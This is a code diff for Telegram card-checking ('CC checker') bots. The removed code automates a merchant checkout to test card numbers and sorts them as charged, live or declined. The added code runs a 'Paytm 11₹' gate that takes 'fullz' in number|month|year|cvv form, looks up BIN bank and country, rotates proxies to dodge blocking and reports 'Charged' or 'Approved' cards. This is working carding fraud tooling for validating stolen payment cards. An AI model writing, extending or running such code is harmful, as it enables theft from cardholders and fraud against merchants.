-        if not rid: return ("ERROR", rid, {"msg":"no receipt"})
-        url = f"{self.graphql_base}/checkouts/unstable/graphql"; h = self.gql_headers()
-        last = None
-        for i in range(tries):
-            try: r = self.session.post(url, json={"query":_POLL_QUERY,"operationName":"PollForReceipt",
-                    "variables":{"receiptId":rid,"sessionToken":self.session_token}}, headers=h)
-            except Exception: time.sleep(delay); continue
-            if r.status_code != 200: time.sleep(delay); continue
-            try: res = r.json()
-            except Exception: time.sleep(delay); continue
-            rec = (res.get("data") or {}).get("receipt") or {}
-            tn = rec.get("__typename",""); last = tn
-            if tn == "ProcessedReceipt" or rec.get("orderIdentity"): return ("CHARGED", rid, rec)
-            if tn == "FailedReceipt":
-                e = rec.get("processingError") or {}; code = e.get("code","UNKNOWN"); msg = e.get("messageUntranslated","")
-                if "CAPTCHA" in code.upper(): return ("CAPTCHA", rid, {"code":code,"msg":msg})
-                return ("DECLINED", rid, {"code":code,"msg":msg})
-            if tn == "ActionRequiredReceipt": return ("ACTION_REQUIRED", rid, rec)
-            time.sleep(delay)
-        return ("PENDING", rid, {"msg":f"timeout last={last}"})
+async def get_bin_details(cc, http_session):
+    try:
+        bin_info     = await lookup_bin_details(cc[:6], http_session)
+        brand        = (bin_info.get("brand")        or "N/A").upper()
+        card_type    = (bin_info.get("card_type")    or "N/A").upper()
+        level        = (bin_info.get("level")        or "N/A").upper()
+        bank         = (bin_info.get("bank")         or "N/A").upper()
+        country_name = (bin_info.get("country_name") or "N/A").upper()
+        flag         = bin_info.get("country_flag") or ""
+        currency     = "N/A"
+        if country_name != "N/A":
+            country = pycountry.countries.get(name=country_name.title())
+            if country:
+                curr = pycountry.currencies.get(numeric=country.numeric)
+                if curr:
+                    currency = curr.alpha_3
+        return brand, card_type, level, bank, country_name, flag, currency
+    except Exception:
+        return "N/A", "N/A", "N/A", "N/A", "N/A", "", "N/A"
 
-    def submit(self, sid, a):
-        if not (self.session_token and sid): return None
-        if not self.payment_method_identifier: return {"__reject__":"NO_PAYMENT_METHOD_IDENTIFIER"}
-        url = f"{self.graphql_base}/checkouts/unstable/graphql"; h = self.gql_headers()
-        p = self.submit_payload(sid, a)
-        for n in range(12):
-            try: r = self.session.post(url, json=p, headers=h)
-            except Exception: return None
-            try: res = r.json()
-            except Exception: return None
-            if "errors" in res and res.get("data") is None: return None
-            sub = (res.get("data") or {}).get("submitForCompletion", {})
-            tn = sub.get("__typename","")
-            if tn in ("SubmitSuccess","SubmitAlreadyAccepted","SubmittedForCompletion"):
-                return (sub.get("receipt") or {}).get("id")
-            if tn == "Throttled":
-                self.queue_token = sub.get("queueToken", self.queue_token)
-                time.sleep(max(1.0, (sub.get("pollAfter",1000) or 1000)/1000.0))
-                p["variables"]["input"]["queueToken"] = self.queue_token; continue
-            if tn == "CheckpointDenied": return {"__reject__":"CAPTCHA_REQUIRED"}
-            if tn == "SubmitRejected":
-                codes = [e.get("code","") for e in sub.get("errors",[])]
-                if any(c in codes for c in ("WAITING_PENDING_TERMS","TAX_NEW_TAX_MUST_BE_ACCEPTED","PENDINGTERMVIOLATION")):
-                    return {"__reject__":"WAITING_PENDING_TERMS"}
-                if "PAYMENTS_PROPOSED_GATEWAY_UNAVAILABLE" in codes: return {"__reject__":"PAYMENTS_PROPOSED_GATEWAY_UNAVAILABLE"}
-                if any(c in SITE_SKIP for c in codes): return {"__reject__":codes[0]}
-                return {"__reject__":codes[0] if codes else "SUBMIT_REJECTED"}
-            if tn == "SubmitFailed": return None
-            time.sleep(0.5)
+
+def parse_fullz(text: str):
+    parts = text.strip().split("|")
+    if len(parts) != 4:
+        return None
+    card, mm, yyy, cvv = parts
+    card = card.strip(); mm = mm.strip(); yyy = yyy.strip(); cvv = cvv.strip()
+    if len(yyy) == 2:
+        yyy = "20" + yyy
+    return card, mm, yyy, cvv
+
+
+async def getcards(lista):
+    try:
+        pattern = r'(\d{15,18})[\/\s:|-]*?(\d{1,2})[\/\s:|-]*?(\d{2,4})[\/\s:|-]*?(\d{3,4})'
+        pips    = re.findall(pattern, lista)
+        return pips[0] if pips else None
+    except Exception:
         return None
 
-    def run(self, cc):
-        if not self.init_session(): return ("ERROR","session_init_failed")
-        if not self.cheapest(): return ("ERROR","no_product")
-        if not self.add_cart(): return ("ERROR","cart_add_failed")
-        if not self.start_checkout(): return ("ERROR","checkout_start_failed")
-        if not self.extract_tokens(): return ("ERROR","no_session_token")
-        if not self.payment_method_identifier: return ("GATEWAY_UNAVAILABLE","NO_PAYMENT_METHOD_IDENTIFIER")
-        sid = self.vault(cc)
-        if not sid: return ("ERROR","vault_failed")
-        a = self.addr()
-        res = self.submit(sid, a)
-        if isinstance(res, dict) and "__reject__" in res:
-            code = res["__reject__"]
-            if code in CCN_LIVE_CODES: return ("CCN_LIVE", code)
-            if code in APPROVAL_CODES: return ("APPROVED", code)
-            if code == "CAPTCHA_REQUIRED": return ("CAPTCHA", code)
-            if code in ("WAITING_PENDING_TERMS","PAYMENTS_PROPOSED_GATEWAY_UNAVAILABLE"): return ("GATEWAY_UNAVAILABLE", code)
-            return ("DECLINED", code)
-        if not res: return ("ERROR","no_receipt")
-        st, rid, d = self.poll(res)
-        if st == "CHARGED":
-            oi = (d or {}).get("orderIdentity") or {}
-            return ("CHARGED", f"{rid} order={oi.get('id','')}")
-        if st == "DECLINED":
-            code = (d or {}).get("code","UNKNOWN"); msg = (d or {}).get("msg","")
-            if code in CCN_LIVE_CODES: return ("CCN_LIVE", f"{code} | {msg}")
-            return ("DECLINED", f"{code} | {msg}")
-        if st == "CAPTCHA": return ("CAPTCHA", (d or {}).get("code",""))
-        if st == "PENDING": return ("PENDING", str(d))
-        if st == "ACTION_REQUIRED": return ("PENDING","3ds_required")
-        return ("ERROR", str(d))
 
-# ─── job runner ───
-JOB = {"running": False, "total": 0, "done": 0, "current": "", "log": [], "chat_id": None,
-       "msg_id": None, "token": "", "counts": {}}
-JOB_LOCK = threading.Lock()
-
-def _job_notify(text):
-    tok, cid, mid = JOB["token"], JOB["chat_id"], JOB["msg_id"]
-    if not tok or not cid: return
-    if mid: tg_edit(tok, cid, mid, text)
-    else: tg_send(tok, cid, text)
-
-def run_job(cards, proxies, target, token, chat_id, msg_id):
-    with JOB_LOCK:
-        JOB.update({"running":True,"total":len(cards),"done":0,"current":"",
-                    "log":[],"chat_id":chat_id,"msg_id":msg_id,"token":token,"counts":{}})
+async def getmessage(message):
     try:
-        for i, cc in enumerate(cards, 1):
-            JOB["current"] = cc
-            proxy = random.choice(proxies) if proxies else None
-            print(f"[JOB] card {i}/{len(cards)} proxy={'yes' if proxy else 'no'}")
-            c = Checker(target, proxy=proxy, verbose=True, log_cb=print)
-            try: cat, detail = c.run(cc)
-            except Exception as e:
-                print(f"[JOB] exception: {e}")
-                cat, detail = "ERROR", str(e)[:150]
-            JOB["counts"][cat] = JOB["counts"].get(cat,0)+1
-            JOB["done"] = i
-            JOB["log"].append(f"[{i}/{len(cards)}] {ICON.get(cat,'•')} {cat} | {detail}")
-            line = f"[{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}] {cc} | {detail}"
-            with open(os.path.join(RES_DIR, f"{cat}.txt"), "a", encoding="utf-8") as f: f.write(line+"\n")
-            summary = "\n".join(JOB["log"][-12:])
-            _job_notify(f"<b>📊 {i}/{len(cards)}</b>\n<pre>{_html.escape(summary)}</pre>")
-            time.sleep(random.uniform(0.8, 2.0))
+        try:
+            msg = message.reply_to_message.text
+        except Exception:
+            parts = message.text.split(None, 1)
+            msg   = parts[1] if len(parts) > 1 else ""
+        validate_msg = await getcards(msg)
+        return validate_msg if validate_msg is not None else False
+    except Exception:
+        return False
+
+
+def _status_label(status: str) -> str:
+    if status == "CHARGED":
+        return "Charged 🔥"
+    if status == "APPROVED":
+        return "Approved ✅"
+    if status == "3DS":
+        return "3DS ❌"
+    if status == "ERROR":
+        return "Error ⚠️"
+    return "Decline ❌"
+
+
+def _build_result(
+    status: str, msg: str, fullz: str, ip: str,
+    bank="N/A", card_type="N/A", brand="N/A", level="N/A",
+    country_name="N/A", flag="", bin_code="", extra_label="",
+) -> str:
+    masked_ip   = mask_ip(ip)
+    status_line = _status_label(status)
+    display     = fmt_msg(msg)
+    msg_line    = (
+        f"Msg: <code>{display}</code>\n"
+        if display and display not in ("N/A", "Payment Successful!") and status != "3DS"
+        else ""
+    )
+    bin_line = f"Bin: <code>{bin_code}</code>\n" if bin_code else ""
+    return (
+        f"<b>CC: <code>{fullz}</code>\n"
+        f"Status: {status_line}\n"
+        f"{msg_line}"
+        f"Gate: Paytm 11₹\n"
+        f"━━━━━━━━━━━━━\n"
+        f"{bin_line}"
+        f"Bank: <code>{bank}</code>\n"
+        f"Type: <code>{card_type} - {brand} - {level}</code>\n"
+        f"Country: <code>{country_name} - {flag}</code>\n"
+        f"T/t: <code>{extra_label}</code> — IP: <code>{masked_ip}</code></b>"
+    )
+
+
+def _build_result_slim(
+    status: str, msg: str, fullz: str, ip: str,
+    bank="N/A", country_name="N/A", flag="", extra_label="",
+) -> str:
+    masked_ip   = mask_ip(ip)
+    status_line = _status_label(status)
+    display     = fmt_msg(msg)
+    msg_line    = (
+        f"Msg: <code>{display}</code>\n"
+        if display and display not in ("N/A", "Payment Successful!") and status != "3DS"
+        else ""
+    )
+    return (
+        f"<b>CC: <code>{fullz}</code>\n"
+        f"Status: {status_line}\n"
+        f"{msg_line}"
+        f"Bank: <code>{bank}</code>\n"
+        f"Country: <code>{country_name} - {flag}</code>\n"
+        f"T/t: <code>{extra_label}</code> — IP: <code>{masked_ip}</code></b>"
+    )
+
+
+def _build_result_txt(
+    status: str, msg: str, fullz: str, ip: str,
+    bank="N/A", card_type="N/A", brand="N/A", level="N/A",
+    country_name="N/A", flag="", extra_label="",
+) -> str:
+    masked_ip   = mask_ip(ip)
+    status_line = _status_label(status)
+    display     = fmt_msg(msg)
+    msg_line    = (
+        f"Msg: <code>{display}</code>\n"
+        if display and display not in ("N/A", "Payment Successful!") and status != "3DS"
+        else ""
+    )
+    return (
+        f"<b>CC: <code>{fullz}</code>\n"
+        f"Status: {status_line}\n"
+        f"{msg_line}"
+        f"Gate: Paytm 11₹\n"
+        f"━━━━━━━━━━━━━\n"
+        f"Bank: <code>{bank}</code>\n"
+        f"Type: <code>{card_type} - {brand} - {level}</code>\n"
+        f"Country: <code>{country_name} - {flag}</code>\n"
+        f"T/t: <code>{extra_label}</code> — IP: <code>{masked_ip}</code></b>"
+    )
+
+
+async def process_single(
+    fullz: str, http_session,
+    client=None, user_id=None, first_name=None, proxy_pool=None,
+    chat_id=None,
+) -> str:
+    parsed = parse_fullz(fullz)
+    if not parsed:
+        return f"<b>❌ Invalid: <code>{fullz}</code></b>"
+
+    card, mm, yyy, cvv = parsed
+    card_expiry = f"{mm}/{yyy}"
+
+    try:
+        start_time = time.time()
+        loop       = asyncio.get_event_loop()
+        raw_status, display_msg, ip, proxy_used = await loop.run_in_executor(
+            executor,
+            lambda: process_card(card, card_expiry, cvv, proxy_pool=proxy_pool)
+        )
+
+        if _is_dead_proxy(display_msg, ip, proxy_used):
+            await _notify_dead_proxy(
+                client, chat_id or user_id, user_id, proxy_used
+            )
+            await update_stats(error=1)
+            return (
+                f"<b>⚠️ Proxy Error on <code>{fullz[:20]}</code>\n"
+                f"Proxy <code>{_proxy_label(proxy_used)}</code> removed</b>"
+            )
+
+        _, _, _, bank, country_name, flag, _ = await get_bin_details(card, http_session)
+        time_taken = f"{time.time() - start_time:.1f} sec."
+
+        if raw_status == "CHARGED":
+            await update_stats(charged=1)
+            if client and user_id and first_name:
+                await send_log(client, "Charged 🔥", user_id, first_name)
+        elif raw_status == "APPROVED":
+            await update_stats(approved=1)
+            if client and user_id and first_name:
+                await send_log(client, "Approved ✅", user_id, first_name)
+        elif raw_status == "3DS":
+            await update_stats(tds=1)
+        elif raw_status == "ERROR":
+            await update_stats(error=1)
+        else:
+            await update_stats(declined=1)
+
+        return _build_result_slim(
+            raw_status, display_msg, fullz, ip,
+            bank=bank, country_name=country_name, flag=flag,
+            extra_label=time_taken,
+        )
+    except Exception:
+        await update_stats(error=1)
+        return f"<b>⚠️ Error on <code>{fullz[:20]}</code>: <code>API Error</code></b>"
+
+
+async def _check_proxy_raw(raw: str, loop) -> tuple:
+    sess = None
+    try:
+        pts = raw.strip().split(":")
+        if len(pts) != 4:
+            return raw, None, "Invalid format"
+        h, port, user, passwd = pts
+        proxy_url = f"http://{user}:{passwd}@{h}:{port}"
+        sess      = _req.Session()
+        sess.proxies.update({"http": proxy_url, "https": proxy_url})
+        ip = await loop.run_in_executor(executor, _get_ip_sync, sess)
+        return (raw, ip, None) if ip else (raw, None, "No response")
+    except Exception as e:
+        return raw, None, str(e)[:40]
     finally:
-        JOB["running"] = False
-        s = "\n".join(f"{ICON.get(k,'•')} {k}: <b>{v}</b>" for k,v in sorted(JOB["counts"].items(), key=lambda x:-x[1]))
-        _job_notify(f"<b>✅ انتهى الفحص</b>\n\n{s}\n\nالبطاقات المتبقية: <b>{JOB['total']}</b>")
-        JOB["chat_id"] = JOB["msg_id"] = JOB["token"] = None
+        if sess:
+            try:
+                sess.close()
+            except Exception:
+                pass
 
-# ─── Bot ───
-BOT_STOP = threading.Event()
-BOT_THREAD = None
 
-def get_kb():
-    return {"inline_keyboard":[
-        [{"text":"🔍 فحص بطاقة","callback_data":"one"},
-         {"text":"📄 فحص ملف","callback_data":"file"}],
-        [{"text":"📋 البطاقات","callback_data":"cards"},
-         {"text":"🌐 البروكسي","callback_data":"prox"}],
-        [{"text":"⚙️ الهدف","callback_data":"target"},
-         {"text":"📊 إحصائيات","callback_data":"stats"}],
-    ]}
+def _get_ip_sync(session):
+    for url in ("https://api.ipify.org", "https://ifconfig.me/ip", "https://icanhazip.com"):
+        try:
+            r = session.get(url, timeout=6)
+            if r.status_code == 200 and r.text.strip():
+                return r.text.strip()
+        except Exception:
+            continue
+    return ""
 
-def handle_update(upd, token, cfg):
-    cid = cfg.get("chat_id")
-    if not cid: return
-    if "callback_query" in upd:
-        q = upd["callback_query"]; data = q.get("data","")
-        chat = str(q["message"]["chat"]["id"])
-        if data == "one":
-            tg_send(token, chat, "🔍 <b>أرسل البطاقة الآن</b>\n<code>number|month|year|cvv</code>")
-        elif data == "file":
-            tg_send(token, chat, "📄 <b>أرسل ملف .txt</b>\nكل سطر بطاقة: <code>number|month|year|cvv</code>")
-        elif data == "cards":
-            lines = read_lines(CARDS_FILE)
-            if not lines: tg_send(token, chat, "📋 ما فيه بطاقات محفوظة.", get_kb())
-            else: tg_send(token, chat, f"📋 <b>البطاقات ({len(lines)})</b>\n<pre>{_html.escape(chr(10).join(lines[:30]))}</pre>", get_kb())
-        elif data == "prox":
-            lines = read_lines(PROXIES_FILE)
-            if not lines: tg_send(token, chat, "🌐 ما فيه بروكسيات.\nأرسل: <code>http://user:pass@host:port</code>", get_kb())
-            else: tg_send(token, chat, f"🌐 <b>البروكسيات ({len(lines)})</b>\n<pre>{_html.escape(chr(10).join(lines[:30]))}</pre>", get_kb())
-        elif data == "target":
-            tg_send(token, chat, f"⚙️ <b>الهدف الحالي</b>\n<code>{_html.escape(cfg.get('target',''))}</code>", get_kb())
-        elif data == "stats":
-            files = sorted(os.listdir(RES_DIR))
-            st = "\n".join(f"{ICON.get(f[:-4],'•')} {f[:-4]}: <b>{len(read_lines(os.path.join(RES_DIR,f)))}</b>" for f in files)
-            tg_send(token, chat, f"<b>📊 الإحصائيات</b>\n\n{st or 'لا يوجد'}", get_kb())
+
+async def _do_proxy_check(loop, proxies: list) -> tuple:
+    results = await asyncio.gather(*[_check_proxy_raw(p, loop) for p in proxies])
+    live = [(r, ip) for r, ip, err in results if ip]
+    dead = [(r, err) for r, ip, err in results if not ip]
+    return live, dead
+
+
+def build_myproxy_text(proxies: list, page: int) -> str:
+    total  = len(proxies)
+    start  = page * MYPROXY_PAGE_SIZE
+    chunk  = proxies[start:start + MYPROXY_PAGE_SIZE]
+    pages  = max(1, (total + MYPROXY_PAGE_SIZE - 1) // MYPROXY_PAGE_SIZE)
+    lines  = "\n".join(
+        f"{start + i + 1}. <code>{p.split(':')[0]}:{p.split(':')[1]}</code>"
+        for i, p in enumerate(chunk)
+    )
+    return (
+        f"<b>📡 Your Proxy Pool — Page {page + 1}/{pages} ({total} total)\n"
+        f"━━━━━━━━━━━━━\n"
+        f"{lines}</b>"
+    )
+
+
+def build_myproxy_kb(proxies: list, page: int, uid: int) -> InlineKeyboardMarkup:
+    total   = len(proxies)
+    pages   = max(1, (total + MYPROXY_PAGE_SIZE - 1) // MYPROXY_PAGE_SIZE)
+    nav_row = []
+    if page > 0:
+        nav_row.append(InlineKeyboardButton("◀️ Back", callback_data=f"myproxy:{uid}:{page - 1}"))
+    if page < pages - 1:
+        nav_row.append(InlineKeyboardButton("Next ▶️", callback_data=f"myproxy:{uid}:{page + 1}"))
+    buttons = []
+    if nav_row:
+        buttons.append(nav_row)
+    buttons.append([InlineKeyboardButton("✖️ Close", callback_data=f"myproxy:{uid}:close")])
+    return InlineKeyboardMarkup(buttons)
+
+
+@app.on_message(filters.command("start") & filters.incoming)
+async def start_handler(client: Client, message: Message):
+    user = message.from_user
+    register_user(user.id, username=user.username or "", first_name=user.first_name or "")
+    await client.send_message(
+        chat_id=message.chat.id,
+        text=(
+            "<b>Paytm 11₹ — @RushVx\n\n"
+            "Commands:\n"
+            "/chk       — check single card\n"
+            "/mchk      — check up to 5 cards (approved only)\n"
+            "— or send a <code>.txt</code> file (approved only).\n"
+            "━━━━━━━━━━━━━\n"
+            "⚠️ Proxy is required for all checks.\n"
+            "/addproxy  — add your own proxies\n"
+            "/myproxy   — view your proxy pool\n"
+            "/clrproxy  — clear your proxy pool\n"
+            "Note: Add Multiple Proxy For Better Result.</b>"
+        ),
+        parse_mode=ParseMode.HTML,
+        reply_to_message_id=message.id,
+        disable_web_page_preview=True,
+    )
+
+
+@app.on_message(filters.command("addproxy") & filters.incoming & filters.private)
+async def addproxy_handler(client: Client, message: Message):
+    if message.reply_to_message and message.reply_to_message.text:
+        raw_text = message.reply_to_message.text.strip()
+    else:
+        parts    = message.text.split(None, 1)
+        raw_text = parts[1].strip() if len(parts) > 1 else ""
+
+    if not raw_text:
+        await message.reply(
+            "<b>Usage: /addproxy IP:PORT:USER:PASS\nOne proxy per line. Max 50 at a time.</b>",
+            parse_mode=ParseMode.HTML,
+        )
         return
 
-    if "message" not in upd: return
-    m = upd["message"]; chat = str(m["chat"]["id"]); text = (m.get("text") or "").strip()
-    if chat != str(cid): return
+    lines = [l.strip() for l in raw_text.split("\n") if l.strip()]
+    if not lines:
+        await message.reply("<b>No proxies found.</b>", parse_mode=ParseMode.HTML)
+        return
+    if len(lines) > 50:
+        lines = lines[:50]
 
-    if text in ("/start", "/menu"):
-        tg_send(token, chat, "🛡️ <b>HORUS Bot</b>\nاختر العملية:", get_kb()); return
-    if text == "/help":
-        tg_send(token, chat, "أرسل بطاقة: <code>4111...|12|2029|123</code>\nأو ملف .txt\nأو بروكسي: <code>http://user:pass@host:port</code>", get_kb()); return
-    if text == "/cards":
-        tg_send(token, chat, f"📋 {len(read_lines(CARDS_FILE))} بطاقة محفوظة.", get_kb()); return
-    if text == "/clear_cards":
-        write_lines(CARDS_FILE, []); tg_send(token, chat, "🧹 تم حذف البطاقات.", get_kb()); return
-    if text == "/clear_prox":
-        write_lines(PROXIES_FILE, []); tg_send(token, chat, "🧹 تم حذف البروكسيات.", get_kb()); return
+    uid        = message.from_user.id
+    status_msg = await message.reply(
+        f"<b>🔍 Checking {len(lines)} proxies...</b>",
+        parse_mode=ParseMode.HTML,
+    )
 
-    if "document" in m:
+    loop       = asyncio.get_event_loop()
+    live, dead = await _do_proxy_check(loop, lines)
+
+    added = skipped = 0
+    for raw, ip in live:
+        ok = add_user_proxy(uid, raw)
+        if ok:
+            added += 1
+        else:
+            skipped += 1
+
+    total_user = len(get_user_proxies(uid))
+    live_lines = "\n".join(f"✅ {ip} — {r.split(':')[0]}" for r, ip in live) or "None"
+    dead_lines = "\n".join(f"❌ {r.split(':')[0]} — {msg}" for r, msg in dead) or "None"
+
+    await status_msg.edit_text(
+        f"<b>📡 Proxy Check Complete\n"
+        f"━━━━━━━━━━━━━\n"
+        f"Checked: {len(lines)}\n"
+        f"Live: {len(live)}\n"
+        f"Dead: {len(dead)}\n"
+        f"Added: {added} | Skipped (dup): {skipped}\n"
+        f"Your pool total: {total_user}\n"
+        f"━━━━━━━━━━━━━\n"
+        f"Live:\n<code>{live_lines}</code>\n"
+        f"━━━━━━━━━━━━━\n"
+        f"Dead:\n<code>{dead_lines}</code></b>",
+        parse_mode=ParseMode.HTML,
+        disable_web_page_preview=True,
+    )
+
+
+@app.on_message(filters.command("myproxy") & filters.incoming & filters.private)
+async def myproxy_handler(client: Client, message: Message):
+    uid     = message.from_user.id
+    proxies = get_user_proxies(uid)
+    if not proxies:
+        await message.reply(
+            "<b>📡 You have no proxies in your pool.\nUse /addproxy to add some.</b>",
+            parse_mode=ParseMode.HTML,
+        )
+        return
+    await message.reply(
+        build_myproxy_text(proxies, 0),
+        parse_mode=ParseMode.HTML,
+        reply_markup=build_myproxy_kb(proxies, 0, uid),
+    )
+
+
+@app.on_callback_query(filters.regex(r"^myproxy:(\d+):(.+)$"))
+async def cb_myproxy(client: Client, callback: CallbackQuery):
+    parts   = callback.data.split(":")
+    req_uid = int(parts[1])
+    action  = parts[2]
+    uid     = callback.from_user.id
+
+    if uid != req_uid:
+        await callback.answer("Not your session.", show_alert=True)
+        return
+
+    if action == "close":
         try:
-            fobj = m["document"]; fid = fobj["file_id"]
-            r = tg(token, "getFile", file_id=fid)
-            if r.get("ok"):
-                fp = r["result"]["file_path"]
-                raw = _plain_requests.get(f"https://api.telegram.org/file/bot{token}/{fp}", timeout=30).text
-                lines = [l.strip() for l in raw.splitlines() if l.strip()]
-                fname = fobj.get("file_name","").lower()
-                if "prox" in fname or all("@" in l for l in lines[:5]):
-                    write_lines(PROXIES_FILE, read_lines(PROXIES_FILE) + lines)
-                    tg_send(token, chat, f"🌐 تم حفظ {len(lines)} بروكسي.", get_kb())
+            await callback.message.delete()
+        except Exception:
+            pass
+        await callback.answer()
+        return
+
+    page    = int(action)
+    proxies = get_user_proxies(uid)
+    if not proxies:
+        await callback.answer("Your pool is empty.", show_alert=True)
+        return
+
+    await callback.message.edit_text(
+        build_myproxy_text(proxies, page),
+        parse_mode=ParseMode.HTML,
+        reply_markup=build_myproxy_kb(proxies, page, uid),
+    )
+    await callback.answer()
+
+
+@app.on_message(filters.command("clrproxy") & filters.incoming & filters.private)
+async def clrproxy_handler(client: Client, message: Message):
+    clear_user_proxies(message.from_user.id)
+    await message.reply("<b>🗑 Your proxy pool has been cleared.</b>", parse_mode=ParseMode.HTML)
+
+
+@app.on_message(filters.command("stats") & filters.incoming & filters.user(ADMIN_ID))
+async def stats_handler(client: Client, message: Message):
+    data  = load_stats()
+    users = load_users()
+    await client.send_message(
+        chat_id=message.chat.id,
+        text=(
+            f"<b>📊 Bot Stats\n"
+            f"━━━━━━━━━━━━━\n"
+            f"Total Users: {len(users)}\n"
+            f"━━━━━━━━━━━━━\n"
+            f"Charged: {data.get('charged', 0)}\n"
+            f"Approved: {data.get('approved', 0)}\n"
+            f"3DS: {data.get('tds', 0)}\n"
+            f"Decline: {data.get('declined', 0)}\n"
+            f"Error: {data.get('error', 0)}\n"
+            f"━━━━━━━━━━━━━\n"
+            f"Total Checked: {data.get('total_checked', 0)}</b>"
+        ),
+        parse_mode=ParseMode.HTML,
+        reply_to_message_id=message.id,
+        disable_web_page_preview=True,
+    )
+
+
+@app.on_message(filters.command("approve") & filters.incoming & filters.user(ADMIN_ID))
+async def approve_handler(client: Client, message: Message):
+    args = message.text.split()
+    if len(args) < 2:
+        await message.reply("<b>Usage: /approve {user_id}</b>", parse_mode=ParseMode.HTML)
+        return
+    target = args[1].strip()
+    data   = load_users()
+    if target not in data:
+        await message.reply("<b>❌ User not found.</b>", parse_mode=ParseMode.HTML)
+        return
+    data[target]["approved"] = True
+    save_users(data)
+    await message.reply(f"<b>✅ User <code>{target}</code> approved.</b>", parse_mode=ParseMode.HTML)
+
+
+@app.on_message(filters.command("unapprove") & filters.incoming & filters.user(ADMIN_ID))
+async def unapprove_handler(client: Client, message: Message):
+    args = message.text.split()
+    if len(args) < 2:
+        await message.reply("<b>Usage: /unapprove {user_id}</b>", parse_mode=ParseMode.HTML)
+        return
+    target = args[1].strip()
+    data   = load_users()
+    if target not in data:
+        await message.reply("<b>❌ User not found.</b>", parse_mode=ParseMode.HTML)
+        return
+    data[target]["approved"] = False
+    save_users(data)
+    await message.reply(f"<b>✅ User <code>{target}</code> approval revoked.</b>", parse_mode=ParseMode.HTML)
+
+
+@app.on_message(filters.command("bcast") & filters.incoming & filters.user(ADMIN_ID))
+async def bcast_handler(client: Client, message: Message):
+    args         = message.text.split(None, 1)
+    caption_text = args[1].strip() if len(args) > 1 else ""
+
+    reply = message.reply_to_message
+    media_group_items = None
+    media_file_id = None
+
+    if reply:
+        if reply.media_group_id:
+            try:
+                album = await client.get_media_group(reply.chat.id, reply.id)
+                media_group_items = album[:10]
+            except Exception:
+                pass
+        
+        if not media_group_items:
+            for attr in ("document", "video", "photo", "audio", "voice", "animation", "video_note", "sticker"):
+                obj = getattr(reply, attr, None)
+                if obj:
+                    file_id = getattr(obj, "file_id", None)
+                    if file_id:
+                        media_file_id = file_id
+                        break
+
+    if not media_group_items and not media_file_id and not caption_text:
+        await message.reply(
+            "<b>Usage:\n"
+            "/bcast {message}\n"
+            "OR reply to a file/album with /bcast {caption}</b>",
+            parse_mode=ParseMode.HTML,
+        )
+        return
+
+    users      = get_all_users()
+    total      = len(users)
+    sent       = 0
+    failed     = 0
+
+    if media_group_items:
+        kind = f"album ({len(media_group_items)} files)"
+    elif media_file_id:
+        kind = "media"
+    else:
+        kind = "text"
+
+    status_msg = await message.reply(
+        f"<b>📢 Broadcasting ({kind}) to {total} users...</b>",
+        parse_mode=ParseMode.HTML,
+    )
+
+    for uid in users:
+        try:
+            if media_group_items:
+                media_list = []
+                for i, msg in enumerate(media_group_items):
+                    kwargs = {}
+                    if i == 0 and caption_text:
+                        kwargs["caption"]    = caption_text
+                        kwargs["parse_mode"] = ParseMode.HTML
+
+                    if msg.document:
+                        media_list.append(InputMediaDocument(msg.document.file_id, **kwargs))
+                    elif msg.video:
+                        media_list.append(InputMediaVideo(msg.video.file_id, **kwargs))
+                    elif msg.photo:
+                        media_list.append(InputMediaPhoto(msg.photo.file_id, **kwargs))
+                    elif msg.audio:
+                        media_list.append(InputMediaAudio(msg.audio.file_id, **kwargs))
+                
+                if media_list:
+                    await client.send_media_group(chat_id=uid, media=media_list)
                 else:
-                    if JOB["running"]:
-                        tg_send(token, chat, "⏳ فحص شغال حالياً، انتظر."); return
-                    msg = tg_send(token, chat, f"🚀 بدء فحص {len(lines)} بطاقة...")
-                    if msg.get("ok"): JOB["msg_id"] = msg["result"]["message_id"]
-                    t = threading.Thread(target=run_job, args=(lines, read_lines(PROXIES_FILE),
-                        cfg.get("target"), token, chat, JOB.get("msg_id")), daemon=True)
-                    t.start()
+                    failed += 1
+                    continue
+                    
+            elif media_file_id:
+                kwargs = {}
+                if caption_text:
+                    kwargs["caption"]    = caption_text
+                    kwargs["parse_mode"] = ParseMode.HTML
+                await client.send_cached_media(
+                    chat_id=uid,
+                    file_id=media_file_id,
+                    **kwargs,
+                )
+            else:
+                await client.send_message(
+                    chat_id=uid,
+                    text=caption_text,
+                    parse_mode=ParseMode.HTML,
+                    disable_web_page_preview=True,
+                )
+            sent += 1
         except Exception as e:
-            tg_send(token, chat, f"❌ فشل الملف: {e}")
+            failed += 1
+            print(f"[BCAST] Failed for {uid}: {e}", flush=True)
+        
+        if media_group_items:
+            await asyncio.sleep(0.5)
+        else:
+            await asyncio.sleep(0.05)
+
+    await status_msg.edit_text(
+        f"<b>📢 Done ({kind}).\nSent: {sent}\nFailed: {failed}</b>",
+        parse_mode=ParseMode.HTML,
+    )
+
+
+@app.on_message(filters.command("chk") & filters.incoming)
+async def chk_handler(client: Client, message: Message):
+    user_id   = message.from_user.id
+    user_pool = get_user_proxies(user_id)
+
+    if not user_pool:
+        await client.send_message(
+            chat_id=message.chat.id,
+            text=NO_PROXY_MSG,
+            parse_mode=ParseMode.HTML,
+            reply_to_message_id=message.id,
+            disable_web_page_preview=True,
+        )
         return
 
-    if text.startswith("http://") or text.startswith("socks5://") or text.startswith("https://") or ("@" in text and ":" in text):
-        append_line(PROXIES_FILE, text)
-        tg_send(token, chat, f"🌐 تم حفظ البروكسي.\n<code>{_html.escape(text)}</code>", get_kb()); return
+    card_data = await getmessage(message)
 
-    if text.startswith("http"):
-        cfg["target"] = text; save_cfg(cfg)
-        tg_send(token, chat, f"⚙️ تم تبديل الهدف:\n<code>{_html.escape(text)}</code>", get_kb()); return
+    if card_data is False:
+        raw_text = ""
+        if message.reply_to_message and message.reply_to_message.text:
+            raw_text = message.reply_to_message.text
+        else:
+            parts    = message.text.split(None, 1)
+            raw_text = parts[1] if len(parts) > 1 else ""
+        parsed    = await getcards(raw_text) if raw_text else None
+        if parsed:
+            card_data = parsed
+        else:
+            await client.send_message(
+                chat_id=message.chat.id,
+                text="<b>Usage: /chk card|mm|yyyy|cvv</b>",
+                parse_mode=ParseMode.HTML,
+                reply_to_message_id=message.id,
+                disable_web_page_preview=True,
+            )
+            return
 
-    if "|" in text and len(text.split("|")) == 4:
-        if JOB["running"]:
-            tg_send(token, chat, "⏳ فحص شغال حالياً، انتظر."); return
-        append_line(CARDS_FILE, text)
-        proxies = read_lines(PROXIES_FILE)
